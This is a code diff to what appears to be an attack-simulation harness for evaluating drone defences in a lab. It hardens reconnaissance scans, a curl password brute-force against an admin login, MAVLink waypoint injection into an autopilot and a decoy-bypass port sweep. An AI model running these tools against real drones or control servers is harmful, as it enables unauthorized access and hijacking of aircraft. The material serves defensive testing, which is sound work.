@@ -72,7 +72,7 @@ def recon_scan(a, dur, rate):
         timing = os.environ.get("ATT_SCAN_TIMING", "-T5 --min-rate 5000").split()
         cmds.append(["nmap", "-n", "-sS", *timing, "-p", os.environ.get("ATT_SCAN_PORTS", "1-65535"), "-oG", "-",
                      os.environ.get("ATT_SCAN_HOST", "10.13.0.3")])
-    open_ports = {}
+    open_ports, timeouts, failures = {}, 0, []
     for i, cmd in enumerate(cmds):
         if i == 1:
             # the service-port scan also covers every host the sweep found (a moved address such as an ip_shuffle
@@ -89,7 +89,10 @@ def recon_scan(a, dur, rate):
         try:
             r = subprocess.run(cmd, capture_output=True, text=True, timeout=max(60, 2 * dur))
             out = r.stdout
+            if r.returncode != 0:
+                failures.append(f"rc {r.returncode}: {r.stderr.strip()[-120:]}")
         except subprocess.TimeoutExpired as e:
+            timeouts += 1
             out = (e.stdout or b"").decode() if isinstance(e.stdout, bytes) else (e.stdout or "")
             emit(a, "nmap_timeout", cmd=" ".join(cmd[:5]))
         for line in out.splitlines():
@@ -97,6 +100,8 @@ def recon_scan(a, dur, rate):
                 host = line.split()[1]
                 ports = [int(p.split("/")[0]) for p in line.split("Ports:")[1].split(",") if "/open/" in p]
                 open_ports.setdefault(host, set()).update(ports)
+    if failures and not open_ports:                  # nmap itself failed: a tool error, not "nothing was open"
+        raise RuntimeError("nmap failed: " + "; ".join(failures))
     extra = {}
     if os.environ.get("ATT_FINGERPRINT") == "1":
         # protocol fingerprinting (EVAL_CRITERIA §16): read what each open port of the scanned CC sends unasked and
@@ -107,7 +112,8 @@ def recon_scan(a, dur, rate):
         extra = {"fingerprint": {str(p): v for p, v in fp.items()},
                  "mavlink_ports": {host: [p for p, v in fp.items() if v["mavlink"]]},
                  "t_fingerprint_s": round(time.time() - tf, 3)}
-    emit(a, "end", open_ports={h: sorted(p) for h, p in open_ports.items()}, **extra)
+    emit(a, "end", open_ports={h: sorted(p) for h, p in open_ports.items()}, nmap_timeouts=timeouts,
+         nmap_failures=failures, **extra)
 
 
 def _mav_fingerprint(host, port, timeout=2.5):
@@ -161,20 +167,21 @@ def cc_bruteforce(a, dur, rate):
     if os.environ.get("ATT_WORDLIST") == "dvd":
         words = words[:9] + ["ardupilot", "mavlink", "cyberdrone", "skydrone"] + words[9:]
     emit(a, "start")
-    t_end, n, found = time.time() + dur, 0, None
+    t_end, n, unreachable, found = time.time() + dur, 0, 0, None
     while time.time() < t_end and found is None:
         for w in words:
             r = subprocess.run(["curl", "-s", "-m", "3", "-o", "/dev/null", "-w", "%{http_code} %{redirect_url}",
                                 "-d", f"username=admin&password={w}", CC_WEB], capture_output=True, text=True)
             n += 1
             code, _, loc = r.stdout.partition(" ")
+            unreachable += int(code in ("", "000"))              # curl got no HTTP answer at all
             if code in ("301", "302", "303") and "login" not in loc:
                 found = w
                 break
             time.sleep(1.0 / rate)
             if time.time() >= t_end:
                 break
-    emit(a, "end", attempts=n, success=found is not None)
+    emit(a, "end", attempts=n, success=found is not None, unreachable=unreachable)
 
 
 # ----------------------------------------------------------------------------- exfiltration
@@ -217,18 +224,28 @@ def waypoint_inject(a, dur, rate):
     emit(a, "start")
     wps = [(37.2420, -115.7975, 20), (37.2430, -115.7990, 20), (37.2440, -115.8000, 20)]
     m.mav.mission_count_send(m.target_system, m.target_component, len(wps))
-    t_end, sent = time.time() + dur, 0
-    while time.time() < t_end and sent < len(wps):
-        req = m.recv_match(type=["MISSION_REQUEST", "MISSION_REQUEST_INT"], blocking=True, timeout=2)
+    # the autopilot may ask for the same item again when a reply is late (e.g. under rate_limit): answer until every
+    # item was sent and the upload is acknowledged, or the time is up.  Counting replies instead of items made the
+    # tool leave before the last waypoint, which read as "blocked by the mechanism".
+    t_end, sent, replies, ack = time.time() + dur, set(), 0, None
+    while time.time() < t_end:
+        req = m.recv_match(type=["MISSION_REQUEST", "MISSION_REQUEST_INT", "MISSION_ACK"], blocking=True, timeout=2)
         if req is None:
+            continue
+        if req.get_type() == "MISSION_ACK":
+            ack = req.type
+            if len(sent) == len(wps):
+                break
+            continue
+        if not 0 <= req.seq < len(wps):
             continue
         lat, lon, alt = wps[req.seq]
         m.mav.mission_item_int_send(m.target_system, m.target_component, req.seq,
                                     mu.mavlink.MAV_FRAME_GLOBAL_RELATIVE_ALT_INT, mu.mavlink.MAV_CMD_NAV_WAYPOINT,
                                     0, 1, 0, 0, 0, 0, int(lat * 1e7), int(lon * 1e7), alt)
-        sent += 1
-    ack = m.recv_match(type="MISSION_ACK", blocking=True, timeout=3)
-    emit(a, "end", items_sent=sent, ack=getattr(ack, "type", None))
+        sent.add(req.seq)
+        replies += 1
+    emit(a, "end", items_sent=len(sent), items_resent=replies - len(sent), ack=ack)
 
 
 def mode_inject(a, dur, rate):
@@ -345,10 +362,13 @@ def decoy_check(a, dur, rate):
            "has_attitude": "ATTITUDE" in p["types"], "t_decide_s": t_decide, "connected": p["heartbeat"]}
     if verdict == "decoy" and os.environ.get("ATT_BYPASS") == "1":
         tb = time.time()
-        r = subprocess.run(["nmap", "-n", "-sS", "-T5", "--min-rate", "5000", "-p", "1-65535", "-oG", "-", host],
-                           capture_output=True, text=True, timeout=120)
+        try:
+            sweep = subprocess.run(["nmap", "-n", "-sS", "-T5", "--min-rate", "5000", "-p", "1-65535", "-oG", "-",
+                                    host], capture_output=True, text=True, timeout=120).stdout
+        except subprocess.TimeoutExpired:           # the verdict above stands; only the bypass attempt failed
+            sweep, res["bypass_timeout"] = "", True
         ports = []
-        for line in r.stdout.splitlines():
+        for line in sweep.splitlines():
             if "Ports:" in line:
                 ports += [int(q.split("/")[0]) for q in line.split("Ports:")[1].split(",") if "/open/" in q]
         tried, bypass = [], None
